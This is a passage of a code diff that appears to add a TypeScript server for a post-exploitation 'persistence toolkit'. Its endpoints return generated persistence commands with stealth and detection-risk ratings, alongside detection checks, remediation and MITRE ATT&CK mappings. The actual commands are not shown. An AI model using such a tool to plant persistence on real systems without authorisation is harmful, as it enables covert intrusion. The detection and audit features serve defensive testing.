+   693→        
+   694→        logger.audit('Persistence simulation performed', {
+   695→          action: 'SIMULATE_PERSISTENCE',
+   696→          resource: 'persistence-simulation',
+   697→          resourceId: techniqueId,
+   698→          ip: req.headers.get('X-Forwarded-For'),
+   699→          success: true,
+   700→          details: { techniqueName: technique.name }
+   701→        });
+   702→        
+   703→        return middleware.createResponse({
+   704→          simulationId: `SIM-${Date.now()}`,
+   705→          technique: technique.name,
+   706→          techniqueId: technique.id,
+   707→          generatedCommand: command,
+   708→          platform: technique.platform,
+   709→          requiresAdmin: technique.persistenceLevel !== 'user',
+   710→          detectionRisk: technique.detectionDifficulty,
+   711→          stealthRating: `${technique.stealthLevel}/10`,
+   712→          note: 'SIMULATION ONLY - No actual changes made',
+   713→          nextSteps: [
+   714→            '1. Review generated command carefully',
+   715→            '2. Test in isolated lab environment first',
+   716→            '3. Document expected artifacts for detection testing',
+   717→            '4. Verify removal procedure works correctly'
+   718→          ]
+   719→        }, req);
+   720→      }
+   721→      
+   722→      // ==========================================
+   723→      // DETECTION SCAN
+   724→      // ==========================================
+   725→      if (path === '/api/detect/scan' && req.method === 'POST') {
+   726→        const body: DetectionRequest = await req.json();
+   727→        const { scanType, targets } = body;
+   728→        
+   729→        // Return detection commands based on scan type
+   730→        const detectionChecks = techniques.map(t => ({
+   731→          technique: t.name,
+   732→          techniqueId: t.id,
+   733→          platform: t.platform,
+   734→          commands: generateDetectionCommands(t),
+   735→          indicatorsToLookFor: t.indicators.slice(0, 3),
+   736→          priority: t.riskScore > 50 ? 'HIGH' : t.riskScore > 25 ? 'MEDIUM' : 'LOW'
+   737→        }));
+   738→        
+   739→        return middleware.createResponse({
+   740→          scanType: scanType || 'standard',
+   741→          totalChecks: detectionChecks.length,
+   742→          checks: detectionChecks,
+   743→          recommendation: 'Run these commands on target systems to detect persistence mechanisms'
+   744→        }, req);
+   745→      }
+   746→      
+   747→      // ==========================================
+   748→      // AUDIT REPORT GENERATOR
+   749→      // ==========================================
+   750→      if (path === '/api/audit/report' && req.method === 'POST') {
+   751→        const body: AuditRequest = await req.json();
+   752→        const { scope, severityFilter } = body;
+   753→        
+   754→        let reportTechniques = [...techniques];
+   755→        
+   756→        if (scope === 'user') {
+   757→          reportTechniques = reportTechniques.filter(t => t.persistenceLevel === 'user');
+   758→        } else if (scope === 'system') {
+   759→          reportTechniques = reportTechniques.filter(t => 
+   760→            ['admin', 'system', 'kernel'].includes(t.persistenceLevel)
+   761→          );
+   762→        }
+   763→        
+   764→        if (severityFilter && severityFilter.length > 0) {
+   765→          reportTechniques = reportTechniques.filter(t => {
+   766→            const level = t.riskScore > 60 ? 'critical' : t.riskScore > 40 ? 'high' : t.riskScore > 20 ? 'medium' : 'low';
+   767→            return severityFilter.includes(level as any);
+   768→          });
+   769→        }
+   770→        
+   771→        // Calculate statistics
+   772→        const stats = {
+   773→          totalTechniques: reportTechniques.length,
+   774→          byPlatform: {
+   775→            windows: reportTechniques.filter(t => t.platform === 'windows').length,
+   776→            linux: reportTechniques.filter(t => t.platform === 'linux').length,
+   777→            macos: reportTechniques.filter(t => t.platform === 'macos').length
+   778→          },
+   779→          byCategory: {} as Record<string, number>,
+   780→          avgStealthLevel: Math.round(
+   781→            reportTechniques.reduce((sum, t) => sum + t.stealthLevel, 0) / reportTechniques.length * 10
+   782→          ) / 10,
+   783→          avgRiskScore: Math.round(
+   784→            reportTechniques.reduce((sum, t) => sum + t.riskScore, 0) / reportTechniques.length
+   785→          ),
+   786→          mitreCoverage: [...new Set(reportTechniques.flatMap(t => t.mitreId))].length
+   787→        };
+   788→        
+   789→        reportTechniques.forEach(t => {
+   790→          stats.byCategory[t.category] = (stats.byCategory[t.category] || 0) + 1;
+   791→        });
+   792→        
+   793→        return middleware.createResponse({
+   794→          timestamp: new Date().toISOString(),
+   795→          scope: scope || 'full',
+   796→          statistics: stats,
+   797→          techniques: reportTechniques.map(t => ({
+   798→            id: t.id,
+   799→            name: t.name,
+   800→            platform: t.platform,
+   801→            category: t.category,
+   802→            riskScore: t.riskScore,
+   803→            stealthLevel: t.stealthLevel,
+   804→            mitreId: t.mitreId,
+   805→            detectionDifficulty: t.detectionDifficulty,
+   806→            remediation: t.remediation
+   807→          })),
+   808→          recommendations: [
+   809→            'Implement endpoint detection and response (EDR) solution',
+   810→            'Enable comprehensive logging of persistence-related activities',
+   811→            'Conduct regular audits of persistence mechanisms',
+   812→            'Use application whitelisting where possible',
+   813→            'Monitor for creation/modification of persistence artifacts'
+   814→          ]
+   815→        }, req);
+   816→      }
+   817→      
+   818→      // ==========================================
+   819→      // GET CATEGORIES
+   820→      // ==========================================
+   821→      if (path === '/api/categories' && req.method === 'GET') {
+   822→        return middleware.createResponse({
+   823→          categories: [...new Set(techniques.map(t => t.category))],
+   824→          platforms: [...new Set(techniques.map(t => t.platform))],
+   825→          difficulties: [...new Set(techniques.map(t => t.difficulty))],
+   826→          persistenceLevels: [...new Set(techniques.map(t => t.persistenceLevel))]
+   827→        }, req);
+   828→      }
+   829→      
+   830→      // ==========================================
+   831→      // MITRE ATT&CK MAPPING
+   832→      // ==========================================
+   833→      if (path === '/api/mitre/mapping' && req.method === 'GET') {
+   834→        const mitreId = url.searchParams.get('id');
+   835→        
+   836→        if (mitreId) {
+   837→          const mapped = getTechniquesByMitre(mitreId);
+   838→          return middleware.createResponse({
+   839→            mitreId,
+   840→            techniqueCount: mapped.length,
+   841→            techniques: mapped.map(t => ({
+   842→              id: t.id,
+   843→              name: t.name,
+   844→              platform: t.platform,
+   845→              description: t.description
+   846→            }))
+   847→          }, req);
+   848→        }
+   849→        
+   850→        // Return all unique MITRE IDs
+   851→        const allMitreIds = [...new Set(techniques.flatMap(t => t.mitreId))];
+   852→        const mapping = allMitreIds.map(id => ({
+   853→          id,
+   854→          techniqueCount: getTechniquesByMitre(id).length,
+   855→          techniques: getTechniquesByMitre(id).map(t => ({ id: t.id, name: t.name }))
+   856→        }));
+   857→        
+   858→        return middleware.createResponse({ mapping }, req);
+   859→      }
+   860→      
+   861→      // 404 Handler
+   862→      return middleware.createResponse({
+   863→        error: 'Not Found',
+   864→        endpoints: [
+   865→          'GET /health',
+   866→          'GET /api/techniques?platform=&category=',
+   867→          'GET /api/techniques/:id',
+   868→          'POST /api/simulate',
+   869→          'POST /api/detect/scan',
+   870→          'POST /api/audit/report',
+   871→          'GET /api/categories',
+   872→          'GET /api/mitre/mapping?id='
+   873→        ]
+   874→      }, req, { status: 404 });
+   875→      
+   876→    } catch (error: any) {
+   877→      logger.error('Request processing failed', error, { path });
+   878→      return middleware.createResponse(
+   879→        { error: error.message || 'Internal server error' },
+   880→        req,
+   881→        { status: 500 }
+   882→      );
+   883→    }
+   884→  }
+   885→});
+   886→
+   887→// ============================================================================
+   888→// STARTUP
+   889→// ============================================================================
+   890→
+   891→console.log(`
+   892→╔═══════════════════════════════════════════════════════════════╗
+   893→║                                                               ║
+   894→║   🎯 SECURITI PERSISTENCE TOOLKIT (REAL)                      ║
+   895→║   ─────────────────────────────                               ║
+   896→║   Post-Exploitation Persistence Database                       ║
+   897→║                                                               ║
+   898→║   ⚠️  WARNING: Real persistence mechanisms!           ⚠️   ║
+   899→║   For AUTHORIZED security testing only!                        ║
+   900→║                                                               ║
+   901→║   Features:                                                   ║
+   902→║   • ${techniques.length} Real Persistence Techniques                     ║
+   903→║   • Windows (${techniques.filter(t => t.platform === 'windows').length})               ║
+   904→║   • Linux (${techniques.filter(t => t.platform === 'linux').length})                 ║
+   905→║   • macOS (${techniques.filter(t => t.platform === 'macos').length})                 ║
+   906→║   • MITRE ATT&CK Mapping                                      ║
+   907→║   • Detection Methods                                         ║
+   908→║   • Remediation Procedures                                    ║
+   909→║   • Risk Scoring                                              ║
+   910→║   • Stealth Level Analysis                                    ║
+   911→║   • Simulation Engine                                         ║
+   912→║   • Audit Report Generator                                     ║
+   913→║   • Authentication Required                                   ║
+   914→║   • Full Audit Logging                                        ║
+   915→║                                                               ║
+   916→║   Port: ${PORT}                                                  ║
+   917→║   Status: Running ✅                                          ║
+   918→║                                                               ║
+   919→╚═══════════════════════════════════════════════════════════════╝
+   920→`);
+   921→
+   922→logger.info('Persistence Toolkit started', { port: PORT, mode: 'REAL', totalTechniques: techniques.length });
+   923→
+   924→export { server };
+   925→
